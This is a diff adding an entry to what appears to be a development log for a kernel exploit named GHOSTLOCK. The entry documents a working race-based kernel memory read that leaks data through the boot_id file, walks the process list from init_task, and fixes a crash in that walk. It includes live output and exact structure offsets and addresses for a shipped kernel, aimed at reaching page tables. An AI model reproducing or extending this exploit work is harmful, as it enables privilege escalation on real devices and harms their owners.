@@ -1635,3 +1635,31 @@ Two systematic bugs found and fixed in the fire loop:
 - a fire that misses leaves the boot_id data slot on the previous
   address, so an exactly repeated readback is treated as a miss and the
   same step is retried (up to 4 times).
+
+## Read chain walks the process list (2026-11-09, on device)
+
+`GHOSTLOCK_CHAIN=1` now reads `init_task.tasks.prev` first (newest task),
+then walks backwards. First two fires of a live run:
+
+```
+CHAIN start init=ffffff800ad2f980 va=0000007a44a33000 fires=4000
+post-fire boot_id=00705688-c1ff-ffff-98d9-dc0a80ffffff
+CHAIN step=0 val=ffffffc188567000 task=ffffffc188566ac0 done=0
+post-fire boot_id=676c7863-6869-6c64-98d9-dc0a80ffffff
+CHAIN step=1 val=646c696863786c67 task=ffffffc188566ac0 done=0   ("glxchild")
+```
+
+Both reads landed (the boot_id mirror shows the little-endian bytes of
+the read qword, e.g. `676c7863...` = "glxc"). The first node is the
+newest task, which is the race child; the parent (`glx9z3q`) follows it
+in `tasks.prev` order.
+
+Bug found in the walk: on a comm mismatch the code fed the *comm value*
+back as the next list node (`node = v - tasks_prev`), producing a
+wild address and a `Unable to handle kernel paging request`. Fixed by
+keeping the actual `tasks` node address (`node = v`, `task = v -
+0x540`) and using `node + 0x548` for the next `prev`.
+
+Shipped-binary chain constants used: `tasks` 0x540, `tasks.prev` 0x548,
+`mm` 0x590, `mm->pgd` 0x58, `comm` 0x800, `memstart_addr`
+0xffffff800a4c04c0, `PGTABLE` 3-level VA39 (shifts 30/21/12).
